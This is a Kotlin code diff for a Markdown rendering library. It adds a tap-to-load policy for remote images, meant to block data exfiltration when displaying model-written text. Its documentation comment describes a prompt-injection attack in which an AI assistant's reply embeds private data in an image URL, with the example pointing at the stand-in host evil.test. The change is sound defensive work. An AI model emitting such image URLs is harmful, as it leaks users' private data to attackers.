@@ -164,6 +164,30 @@ public data class MarkdownStyle(
 }
 
 /**
+ * Controls when [Markdown] and [StreamingMarkdown] load images from non-local URLs.
+ *
+ * Markdown images whose URLs point to a remote host (such as `https://` or `http://`) trigger an
+ * outbound request as soon as the block renders. In untrusted or model-written text (for example
+ * AI assistant replies exposed to prompt injection), an attacker can embed private data in an
+ * image URL (`![](https://evil.test/?q=...)`) to exfiltrate it without any tool call or approval.
+ *
+ * Use [OnTap] whenever rendering untrusted or model-generated Markdown so remote images render as
+ * a tap-to-load button naming the host and only load after the person taps. Local device schemes
+ * (`file`, `content`, and `android.resource`) continue to load directly. Use [Load] (the default)
+ * for trusted first-party documents.
+ */
+public enum class RemoteImagePolicy {
+    /** Load all images immediately when rendered (the default). */
+    Load,
+
+    /**
+     * Render remote images (any URL outside the local `file`, `content`, and `android.resource`
+     * schemes) as a tap-to-load placeholder naming the host; load only after the person taps.
+     */
+    OnTap,
+}
+
+/**
  * Behavioral & chrome configuration for [Markdown] and [StreamingMarkdown] components.
  *
  * Separate from [MarkdownStyle] so design systems can customize labels, toggles, formatters, and
@@ -214,6 +238,11 @@ public data class MarkdownComponents(
     public val formatCitationLabel: (MarkdownInline.Citation) -> String = { cite ->
         "[${cite.displayLabel}]"
     },
+    /**
+     * Controls whether remote images load immediately ([RemoteImagePolicy.Load]) or require a tap
+     * ([RemoteImagePolicy.OnTap]) to prevent URL-based data exfiltration in untrusted text.
+     */
+    public val remoteImages: RemoteImagePolicy = RemoteImagePolicy.Load,
 ) {
     public companion object {
         /** Default unstyled component behaviors and labels. */
